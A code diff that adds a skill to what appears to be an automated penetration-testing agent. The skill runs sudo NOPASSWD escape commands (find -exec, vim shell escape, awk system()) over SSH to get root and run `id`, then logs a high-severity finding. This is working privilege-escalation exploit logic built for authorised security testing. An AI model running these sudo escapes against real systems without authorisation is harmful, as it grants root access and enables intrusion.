@@ -30,6 +30,55 @@ ENUM: List[Dict[str, Any]] = [
 ]
 
 
+class PrivescProofSkill(Skill):
+    """After enumeration, prove a discovered sudo vector by running `id` as root."""
+
+    name = "privesc_proof"
+    description = "Safely prove a sudo NOPASSWD vector yields root."
+    max_steps = 2
+
+    PROOFS = {
+        "find": "sudo find / -maxdepth 0 -exec id \\;",
+        "vim": "sudo vim -es -c ':!id' -c ':q'",
+        "awk": "sudo awk 'BEGIN {system(\"id\")}'",
+        "nano": "echo | sudo nano --version >/dev/null",
+        "man": "sudo man -P cat man | head -1",
+    }
+
+    def __init__(self):
+        self._attempted = False
+
+    def propose(self, ctx: Context) -> Optional[Dict[str, Any]]:
+        if self._attempted or not ctx.fact("ssh_target") or not ctx.fact("sudo_nopasswd"):
+            return None
+        lines = ctx.fact("sudo_nopasswd") or []
+        for line in lines:
+            m = re.search(r"NOPASSWD:\s*(\S+)", line)
+            if not m:
+                continue
+            binary = m.group(1).split("/")[-1]
+            proof = self.PROOFS.get(binary)
+            if proof:
+                self._attempted = True
+                return {"tool": "ssh_exec", "target": ctx.target, "params": {"cmd": f"{proof} 2>&1 | head -5"}}
+        self._attempted = True
+        return None
+
+    def observe(self, ctx: Context, result: Result) -> None:
+        text = result.data.get("text", "") or ""
+        if re.search(r"uid=0\(root\)", text):
+            ctx.set_fact("root_proof", text.strip()[:300], source=self.name)
+            ctx.validator.add(
+                title="privesc: root shell via sudo NOPASSWD",
+                evidence=text[:800],
+                proof_level=4,
+                cvss={"vector": "CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H", "score": 7.8, "severity": "high"},
+            )
+
+    def done(self, ctx: Context) -> bool:
+        return self._attempted or bool(ctx.fact("root_proof"))
+
+
 class SshPrivescSkill(Skill):
     name = "ssh_privesc_enum"
     description = "Enumerate a Linux host over SSH for privilege-escalation vectors and flags."
